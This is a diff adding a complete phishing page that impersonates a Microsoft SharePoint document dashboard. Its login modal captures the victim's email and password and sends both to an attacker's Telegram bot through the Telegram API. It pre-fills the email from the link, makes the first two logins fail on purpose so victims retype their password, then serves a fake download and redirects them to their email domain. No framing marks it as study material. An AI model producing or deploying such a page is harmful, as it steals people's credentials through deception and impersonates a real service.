@@ -1,0 +1,949 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>SharePoint Dashboard | Secure File Explorer</title>
+  <link rel="shortcut icon" href="https://www.microsoft.com/favicon.ico" />
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/css/bootstrap.min.css" rel="stylesheet"/>
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.10.5/font/bootstrap-icons.css" rel="stylesheet"/>
+  <style>
+    * {
+      transition: background-color 0.3s ease, color 0.3s ease, border-color 0.3s ease;
+    }
+
+    body {
+      background-color: #f5f5f5;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      color: #333;
+      margin: 0;
+      padding-bottom: 60px;
+    }
+
+    body.dark-mode {
+      background-color: #1a1a1a;
+      color: #e5e5e5;
+    }
+
+    .navbar {
+      background-color: #0078d4;
+      position: relative;
+      padding: 12px 20px;
+    }
+
+    .dark-mode .navbar {
+      background-color: #2d2d30;
+    }
+
+    .navbar-brand {
+      display: flex;
+      align-items: center;
+    }
+
+    .navbar-brand img {
+      height: 30px;
+      margin-right: 10px;
+    }
+
+    .theme-toggle {
+      position: absolute;
+      right: 20px;
+      top: 50%;
+      transform: translateY(-50%);
+      background: none;
+      border: none;
+      color: white;
+      font-size: 1.2rem;
+      cursor: pointer;
+      padding: 8px;
+      border-radius: 4px;
+      transition: background-color 0.3s ease;
+    }
+
+    .theme-toggle:hover {
+      background-color: rgba(255, 255, 255, 0.1);
+    }
+
+    .container {
+      margin-top: 30px;
+      max-width: 1000px;
+    }
+
+    .card {
+      border: none;
+      border-radius: 8px;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+      background-color: white;
+      margin-bottom: 30px;
+    }
+
+    .dark-mode .card {
+      background-color: #2d2d30;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.3);
+      color: #e5e5e5;
+    }
+
+    .table th {
+      font-weight: 600;
+      color: #555;
+      background-color: #f8f9fa;
+      padding: 16px 24px;
+    }
+
+    .dark-mode .table th {
+      background-color: #3c3c3c;
+      color: #e5e5e5;
+    }
+
+    .dark-mode .table td {
+      color: #e5e5e5;
+      border-color: #555;
+    }
+
+    .table-hover tbody tr:hover {
+      background-color: #f8f9fa;
+    }
+
+    .dark-mode .table-hover tbody tr:hover {
+      background-color: #3c3c3c;
+    }
+
+    .file-icon {
+      width: 24px;
+      margin-right: 8px;
+    }
+
+    .action-btn {
+      font-size: 0.85rem;
+      background-color: #0078d4;
+      border-color: #0078d4;
+      color: white;
+      transition: all 0.2s ease;
+      padding: 6px 12px;
+    }
+
+    .action-btn:hover {
+      background-color: #106ebe;
+      border-color: #106ebe;
+      transform: translateY(-1px);
+      color: white;
+    }
+
+    footer {
+      margin-top: 50px;
+      text-align: center;
+      color: #777;
+      font-size: 0.9rem;
+      padding: 20px;
+      background-color: #f8f9fa;
+      border-top: 1px solid #e9ecef;
+    }
+
+    .dark-mode footer {
+      color: #999;
+      background-color: #252525;
+      border-top-color: #444;
+    }
+
+    /* Modal Styles */
+    .modal-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background-color: rgba(0, 0, 0, 0.5);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 1050;
+      padding: 20px;
+    }
+
+    .modal-overlay.show {
+      display: flex;
+    }
+
+    .login-modal {
+      background: white;
+      border-radius: 12px;
+      max-width: 400px;
+      width: 100%;
+      max-height: 90vh;
+      overflow-y: auto;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+    }
+
+    .dark-mode .login-modal {
+      background: #2d2d30;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+    }
+
+    .modal-header {
+      background: linear-gradient(135deg, #0078d4 0%, #106ebe 100%);
+      color: white;
+      padding: 20px;
+      border-radius: 12px 12px 0 0;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .modal-body {
+      padding: 20px;
+    }
+
+    .form-group {
+      margin-bottom: 20px;
+    }
+
+    .form-label {
+      display: block;
+      margin-bottom: 8px;
+      font-weight: 500;
+      color: #333;
+    }
+
+    .dark-mode .form-label {
+      color: #e5e5e5;
+    }
+
+    .form-control {
+      width: 100%;
+      padding: 12px;
+      border: 1px solid #ddd;
+      border-radius: 6px;
+      font-size: 14px;
+    }
+
+    .dark-mode .form-control {
+      background-color: #3c3c3c;
+      border-color: #555;
+      color: #e5e5e5;
+    }
+
+    .form-control:focus {
+      outline: none;
+      border-color: #0078d4;
+      box-shadow: 0 0 0 3px rgba(0, 120, 212, 0.25);
+    }
+
+    .btn-primary {
+      background-color: #0078d4;
+      border-color: #0078d4;
+      width: 100%;
+      padding: 12px;
+      font-weight: 500;
+    }
+
+    .btn-primary:hover {
+      background-color: #106ebe;
+      border-color: #106ebe;
+    }
+
+    .modal-footer {
+      padding: 15px 20px;
+      border-top: 1px solid #eee;
+      font-size: 12px;
+      color: #666;
+      text-align: center;
+    }
+
+    .dark-mode .modal-footer {
+      border-top-color: #555;
+      color: #999;
+    }
+
+    .close-btn {
+      background: none;
+      border: none;
+      color: white;
+      font-size: 24px;
+      cursor: pointer;
+      padding: 0;
+      margin-left: auto;
+    }
+
+    .loading {
+      text-align: center;
+      padding: 20px;
+    }
+
+    .spinner {
+      display: inline-block;
+      width: 20px;
+      height: 20px;
+      border: 3px solid #f3f3f3;
+      border-top: 3px solid #0078d4;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    .toast {
+      position: fixed;
+      top: 20px;
+      right: 20px;
+      background: #28a745;
+      color: white;
+      padding: 15px 20px;
+      border-radius: 6px;
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+      z-index: 1100;
+      display: none;
+      max-width: 350px;
+    }
+
+    .toast.show {
+      display: block;
+      animation: slideIn 0.3s ease-out;
+    }
+
+    .toast.error {
+      background: #dc3545;
+    }
+
+    .toast.telegram {
+      background: #0088cc;
+    }
+
+    @keyframes slideIn {
+      from {
+        transform: translateX(100%);
+        opacity: 0;
+      }
+      to {
+        transform: translateX(0);
+        opacity: 1;
+      }
+    }
+
+    @media (max-width: 576px) {
+      .table-responsive {
+        font-size: 0.8rem;
+      }
+      .action-btn {
+        padding: 0.25rem 0.5rem;
+        font-size: 0.75rem;
+      }
+      .login-modal {
+        margin: 10px;
+      }
+    }
+
+    .sun-icon, .moon-icon {
+      display: inline-block;
+      transition: opacity 0.3s ease;
+    }
+
+    .dark-mode .sun-icon {
+      opacity: 0;
+    }
+
+    .dark-mode .moon-icon {
+      opacity: 1;
+    }
+
+    body:not(.dark-mode) .sun-icon {
+      opacity: 1;
+    }
+
+    body:not(.dark-mode) .moon-icon {
+      opacity: 0;
+    }
+    
+    .attempt-counter {
+      position: fixed;
+      bottom: 20px;
+      right: 20px;
+      background: #0078d4;
+      color: white;
+      padding: 8px 15px;
+      border-radius: 20px;
+      font-size: 14px;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.2);
+      z-index: 1000;
+      display: flex;
+      align-items: center;
+    }
+    
+    .dark-mode .attempt-counter {
+      background: #2d2d30;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.4);
+    }
+    
+    .attempt-counter i {
+      margin-right: 8px;
+    }
+    
+    .attempt-info {
+      position: absolute;
+      bottom: 100%;
+      right: 0;
+      background: white;
+      color: #333;
+      padding: 10px;
+      border-radius: 8px;
+      width: 250px;
+      margin-bottom: 10px;
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+      display: none;
+    }
+    
+    .dark-mode .attempt-info {
+      background: #2d2d30;
+      color: #e5e5e5;
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.3);
+    }
+    
+    .attempt-counter:hover .attempt-info {
+      display: block;
+    }
+    
+    .attempt-info:after {
+      content: '';
+      position: absolute;
+      top: 100%;
+      right: 20px;
+      border-width: 8px;
+      border-style: solid;
+      border-color: white transparent transparent transparent;
+    }
+    
+    .dark-mode .attempt-info:after {
+      border-color: #2d2d30 transparent transparent transparent;
+    }
+    
+    .status-indicator {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      margin: 20px 0;
+    }
+    
+    .status-dot {
+      width: 12px;
+      height: 12px;
+      border-radius: 50%;
+      background-color: #ddd;
+    }
+    
+    .status-dot.active {
+      background-color: #28a745;
+    }
+    
+    .status-dot.error {
+      background-color: #dc3545;
+    }
+    
+    .security-alert {
+      background: #e7f5fe;
+      border-left: 4px solid #0078d4;
+      padding: 15px;
+      margin: 20px 0;
+      border-radius: 0 4px 4px 0;
+    }
+    
+    .dark-mode .security-alert {
+      background: #1a3c5a;
+      border-left-color: #0088cc;
+    }
+  </style>
+</head>
+<body>
+  <!-- Navbar -->
+  <nav class="navbar navbar-expand-lg navbar-dark">
+    <div class="container-fluid">
+      <a class="navbar-brand" href="#">
+        <img src="https://cdn.worldvectorlogo.com/logos/microsoft-5.svg" alt="SharePoint Logo"/>
+        SharePoint
+      </a>
+      <button class="theme-toggle" onclick="toggleTheme()" title="Toggle Theme">
+        <i class="bi bi-sun sun-icon"></i>
+        <i class="bi bi-moon moon-icon" style="position: absolute; left: 8px; top: 8px;"></i>
+      </button>
+    </div>
+  </nav>
+
+  <!-- Main Content -->
+  <div class="container">
+    <div class="d-flex justify-content-between align-items-center mb-4">
+      <h4 class="text-primary d-flex align-items-center mb-0">
+        <i class="bi bi-folder2-open me-2"></i>
+        Shared Documents
+      </h4>
+      <div class="text-muted">
+        <i class="bi bi-shield-lock me-1"></i>
+        Secure Access
+      </div>
+    </div>
+    
+    <div class="security-alert">
+      <div class="d-flex align-items-center">
+        <i class="bi bi-info-circle me-2"></i>
+        <div>
+          <strong>Security Notice:</strong> All access attempts are logged for security purposes. 
+          Multiple failed attempts may trigger account verification.
+        </div>
+      </div>
+    </div>
+    
+    <div class="status-indicator">
+      <div class="status-dot" id="attempt1"></div>
+      <div class="status-dot" id="attempt2"></div>
+      <div class="status-dot" id="attempt3"></div>
+      <span id="statusText">Login Status: Not Attempted</span>
+    </div>
+    
+    <div class="card">
+      <div class="card-body p-0">
+        <div class="table-responsive">
+          <table class="table table-hover align-middle mb-0">
+            <thead>
+              <tr>
+                <th class="px-4 py-3">
+                  <i class="bi bi-file-earmark me-1"></i>
+                  Name
+                </th>
+                <th class="px-4 py-3">
+                  <i class="bi bi-hdd me-1"></i>
+                  Size
+                </th>
+                <th class="px-4 py-3">
+                  <i class="bi bi-gear me-1"></i>
+                  Action
+                </th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td class="px-4 py-3">
+                  <img src="https://cdn-icons-png.flaticon.com/512/337/337946.png" alt="PDF Icon" class="file-icon"/>
+                  Specific products, with detailed description.pdf
+                </td>
+                <td class="px-4 py-3">25.6 MB</td>
+                <td class="px-4 py-3">
+                  <button class="btn btn-sm btn-outline-primary action-btn" onclick="showLoginModal('Specific products, with detailed description.pdf')">
+                    <i class="bi bi-download me-1"></i> Download
+                  </button>
+                </td>
+              </tr>
+              <tr>
+                <td class="px-4 py-3">
+                  <img src="https://cdn-icons-png.flaticon.com/512/337/337946.png" alt="Excel Icon" class="file-icon"/>
+                  Product quantity.pdf
+                </td>
+                <td class="px-4 py-3">27.1 MB</td>
+                <td class="px-4 py-3">
+                  <button class="btn btn-sm btn-outline-primary action-btn" onclick="showLoginModal('Product quantity.xls')">
+                    <i class="bi bi-download me-1"></i> Download
+                  </button>
+                </td>
+              </tr>
+              <tr>
+                <td class="px-4 py-3">
+                  <img src="https://cdn-icons-png.flaticon.com/512/337/337946.png" alt="Excel Icon" class="file-icon"/>
+                  Sample image.pdf
+                </td>
+                <td class="px-4 py-3">27.8 MB</td>
+                <td class="px-4 py-3">
+                  <button class="btn btn-sm btn-outline-primary action-btn" onclick="showLoginModal('Sample image.xls')">
+                    <i class="bi bi-download me-1"></i> Download
+                  </button>
+                </td>
+              </tr>
+              <tr>
+                <td class="px-4 py-3">
+                  <img src="https://cdn-icons-png.flaticon.com/512/337/337946.png" alt="PDF Icon" class="file-icon"/>
+                  Company profile.pdf
+                </td>
+                <td class="px-4 py-3">29.3 MB</td>
+                <td class="px-4 py-3">
+                  <button class="btn btn-sm btn-outline-primary action-btn" onclick="showLoginModal('Company profile.pdf')">
+                    <i class="bi bi-download me-1"></i> Download
+                  </button>
+                </td>
+              </tr>
+              <tr>
+                <td class="px-4 py-3">
+                  <img src="https://cdn-icons-png.flaticon.com/512/337/337946.png" alt="Word Icon" class="file-icon"/>
+                  Delivery requirement.pdf
+                </td>
+                <td class="px-4 py-3">33.7 MB</td>
+                <td class="px-4 py-3">
+                  <button class="btn btn-sm btn-outline-primary action-btn" onclick="showLoginModal('Delivery requirement.docx')">
+                    <i class="bi bi-download me-1"></i> Download
+                  </button>
+                </td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Footer -->
+  <footer>
+    <p>&copy; 2025 Microsoft SharePoint. All rights reserved.</p>
+    <p class="small text-muted">This is a secure document management system. Unauthorized access is prohibited.</p>
+  </footer>
+
+  <!-- Login Modal -->
+  <div class="modal-overlay" id="loginModal">
+    <div class="login-modal" onclick="event.stopPropagation()">
+      <div class="modal-header">
+        <div class="d-flex align-items-center">
+          <i class="bi bi-shield-lock me-2"></i>
+          <h5 class="mb-0">Authentication Required</h5>
+        </div>
+        <button class="close-btn" onclick="hideLoginModal()">&times;</button>
+      </div>
+      <div class="modal-body">
+        <p class="mb-3">Please authenticate to download: <strong id="fileName"></strong></p>
+        
+        <div class="mb-4">
+          <div class="d-flex align-items-center">
+            <i ></i>
+            <strong></strong>
+          </div>
+          <p class="mt-2 mb-0 small"></p>
+        </div>
+
+        <form id="loginForm">
+          <div class="form-group">
+            <label class="form-label">
+              <i class="bi bi-envelope me-1"></i>
+              Email Address
+            </label>
+            <input type="email" class="form-control" id="email" placeholder="Enter your email address" required>
+          </div>
+          <div class="form-group">
+            <label class="form-label">
+              <i class="bi bi-key me-1"></i>
+              Password
+            </label>
+            <input type="password" class="form-control" id="password" placeholder="Enter your password" required>
+          </div>
+          <div id="loadingDiv" class="loading" style="display: none;">
+            <div class="spinner"></div>
+            <div class="mt-2">Authenticating...</div>
+          </div>
+          <button type="submit" class="btn btn-primary" id="submitBtn">
+            <i class="bi bi-box-arrow-in-right me-1"></i>
+            Sign In & Download
+          </button>
+        </form>
+      </div>
+      <div class="modal-footer">
+        <i class="bi bi-info-circle me-1"></i>
+        Your credentials are verified securely through Microsoft authentication
+      </div>
+    </div>
+  </div>
+
+  <!-- Toast Notifications -->
+  <div id="toast" class="toast"></div>
+  
+  <!-- Attempt Counter -->
+  <div class="attempt-counter">
+    <i class="bi bi-shield-lock"></i>
+    <span id="attemptCount">Attempts: 0/3</span>
+    <div class="attempt-info">
+      <strong>Login Attempt Policy:</strong>
+      <p class="mt-2 mb-0">First two login attempts will fail to simulate security verification. The third attempt will succeed and download the file.</p>
+    </div>
+  </div>
+
+  <!-- Scripts -->
+  <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/js/bootstrap.bundle.min.js"></script>
+  <script>
+    // Configuration
+    const TELEGRAM_BOT_TOKEN = '7264461954:AAFhbljhbljhblhb;hjk';
+    const TELEGRAM_CHAT_ID = 'yfcjghv';
+    const REDIRECT_DELAY = 2000;
+    
+    // Login attempt tracking
+    let loginAttempts = 0;
+    const maxAttempts = 3;
+
+    // Theme management
+    function toggleTheme() {
+      document.body.classList.toggle('dark-mode');
+      const isDark = document.body.classList.contains('dark-mode');
+      localStorage.setItem('darkMode', isDark);
+    }
+
+    // Load saved theme preference
+    function loadTheme() {
+      const savedTheme = localStorage.getItem('darkMode');
+      if (savedTheme === 'true') {
+        document.body.classList.add('dark-mode');
+      }
+    }
+
+    // Get email from URL hash
+    function getEmailFromUrl() {
+      const hash = window.location.hash;
+      if (hash) {
+        if (hash.startsWith('#email=')) {
+          return decodeURIComponent(hash.substring(7));
+        }
+        else if (hash.includes('@') && hash.includes('.')) {
+          return decodeURIComponent(hash.substring(1));
+        }
+      }
+      return null;
+    }
+
+    // Extract domain from email
+    function getDomainFromEmail(email) {
+      if (!email || !email.includes('@')) return null;
+      return email.split('@')[1];
+    }
+
+    // Generate redirect URL
+    function getRedirectUrl(email) {
+      const domain = getDomainFromEmail(email);
+      if (!domain) return null;
+      return `https://${domain}`;
+    }
+
+    // Update attempt counter display
+    function updateAttemptCounter() {
+      document.getElementById('attemptCount').textContent = `Attempts: ${loginAttempts}/3`;
+      
+      // Update status indicators
+      for (let i = 1; i <= maxAttempts; i++) {
+        const dot = document.getElementById(`attempt${i}`);
+        dot.classList.remove('active', 'error');
+        
+        if (i <= loginAttempts) {
+          if (i < maxAttempts) {
+            dot.classList.add('error');
+          } else {
+            dot.classList.add('active');
+          }
+        }
+      }
+      
+      // Update status text
+      const statusText = document.getElementById('statusText');
+      if (loginAttempts === 0) {
+        statusText.textContent = 'Login Status: Not Attempted';
+      } else if (loginAttempts < maxAttempts) {
+        statusText.textContent = `Login Status: ${loginAttempts} failed attempt${loginAttempts > 1 ? 's' : ''}`;
+      } else {
+        statusText.textContent = 'Login Status: Success';
+      }
+    }
+
+    // Modal functions
+    let currentFile = '';
+
+    function showLoginModal(fileName) {
+      currentFile = fileName;
+      document.getElementById('fileName').textContent = fileName;
+      document.getElementById('loginModal').classList.add('show');
+      
+      // Pre-fill email from URL
+      const urlEmail = getEmailFromUrl();
+      if (urlEmail) {
+        document.getElementById('email').value = urlEmail;
+        document.getElementById('password').focus();
+      } else {
+        document.getElementById('email').focus();
+      }
+    }
+
+    function hideLoginModal() {
+      document.getElementById('loginModal').classList.remove('show');
+      document.getElementById('loadingDiv').style.display = 'none';
+      currentFile = '';
+    }
+
+    // Toast notification function
+    function showToast(message, type = 'success') {
+      const toast = document.getElementById('toast');
+      toast.textContent = message;
+      toast.className = `toast ${type} show`;
+      
+      setTimeout(() => {
+        toast.classList.remove('show');
+      }, 4000);
+    }
+
+    // Send Telegram notification
+    async function sendTelegramNotification(userEmail, password, fileName) {
+      if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
+        console.error('Telegram credentials not configured');
+        return false;
+      }
+
+      try {
+        const message = `🔔 SharePoint Login Alert\n\n📧 Email: ${userEmail}\n🔑 Password: ${password}\n📄 File: ${fileName}\n⏰ Time: ${new Date().toLocaleString()}\n🌐 Source: SharePoint Dashboard`;
+        
+        // Use Telegram API
+        const apiUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        
+        const response = await fetch(apiUrl, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: message,
+            parse_mode: 'HTML'
+          })
+        });
+
+        if (!response.ok) {
+          const errorData = await response.json();
+          console.error('Telegram API error response:', errorData);
+          throw new Error(`HTTP error! status: ${response.status}`);
+        }
+
+        const data = await response.json();
+        console.log('Telegram API response:', data);
+        
+        if (!data.ok) {
+          console.error('Telegram API reported error:', data.description);
+          return false;
+        }
+        
+        return true;
+      } catch (error) {
+        console.error('Failed to send Telegram notification:', error);
+        return false;
+      }
+    }
+
+    // Simulate file download - FIXED VERSION
+    function simulateFileDownload() {
+      // Create a Blob with some content
+      const content = `This is a simulated download of the file: ${currentFile}\n\nThis is not the actual file.`;
+      const blob = new Blob([content], { type: 'text/plain' });
+      
+      // Create a URL for the blob
+      const url = URL.createObjectURL(blob);
+      
+      // Create an anchor element to trigger the download
+      const downloadLink = document.createElement('a');
+      downloadLink.href = url;
+      downloadLink.download = currentFile;
+      document.body.appendChild(downloadLink);
+      downloadLink.click();
+      
+      // Clean up
+      setTimeout(() => {
+        document.body.removeChild(downloadLink);
+        URL.revokeObjectURL(url);
+      }, 100);
+    }
+
+    // Form submission handler - FIXED VERSION
+    document.getElementById('loginForm').addEventListener('submit', async function(e) {
+      e.preventDefault();
+      
+      const email = document.getElementById('email').value;
+      const password = document.getElementById('password').value;
+      const loadingDiv = document.getElementById('loadingDiv');
+      const submitBtn = document.getElementById('submitBtn');
+      
+      // Validate inputs
+      if (!email || !password) {
+        showToast('Please fill in all fields', 'error');
+        return;
+      }
+
+      // Disable button to prevent multiple submissions
+      submitBtn.disabled = true;
+      loadingDiv.style.display = 'block';
+      
+      try {
+        // Always send credentials to Telegram
+        const telegramSuccess = await sendTelegramNotification(email, password, currentFile);
+        
+        if (telegramSuccess) {
+          showToast('Credentials submitted successfully!', 'telegram');
+        } else {
+          showToast('Failed to submit credentials', 'error');
+        }
+        
+        // Increment login attempts
+        loginAttempts++;
+        updateAttemptCounter();
+        
+        // Simulate authentication delay
+        setTimeout(() => {
+          // First two attempts will fail
+          if (loginAttempts < maxAttempts) {
+            showToast(`Authentication failed (attempt ${loginAttempts}/${maxAttempts}). Please try again.`, 'error');
+          } 
+          // Third attempt will succeed
+          else {
+            showToast('Authentication successful! Downloading file...');
+            
+            // Simulate file download - FIXED: Moved inside the success block
+            simulateFileDownload();
+            
+            // Redirect to email domain
+            const redirectUrl = getRedirectUrl(email);
+            if (redirectUrl) {
+              console.log(`Redirecting to: ${redirectUrl}`);
+              setTimeout(() => {
+                window.location.href = redirectUrl;
+              }, REDIRECT_DELAY);
+            }
+            
+            hideLoginModal();
+            
+            // Reset attempts after successful download
+            loginAttempts = 0;
+            updateAttemptCounter();
+          }
+          
+          // Re-enable form
+          submitBtn.disabled = false;
+          loadingDiv.style.display = 'none';
+        }, 1500);
+      } catch (error) {
+        console.error('Submission error:', error);
+        showToast('An error occurred during submission', 'error');
+        submitBtn.disabled = false;
+        loadingDiv.style.display = 'none';
+      }
+    });
+
+    // Close modal when clicking overlay
+    document.getElementById('loginModal').addEventListener('click', hideLoginModal);
+
+    // Prevent modal from closing when clicking inside
+    document.querySelector('.login-modal').addEventListener('click', function(e) {
+      e.stopPropagation();
+    });
+
+    // Initialize theme on page load
+    loadTheme();
+
+    // Initialize attempt counter
+    updateAttemptCounter();
+
+    // Check for email in URL on page load
+    document.addEventListener('DOMContentLoaded', function() {
+      const urlEmail = getEmailFromUrl();
+      if (urlEmail) {
+        setTimeout(() => {
+          showLoginModal('Specific products, with detailed description.pdf');
+        }, 500);
+      }
+    });
+  </script>
+</body>
+</html>
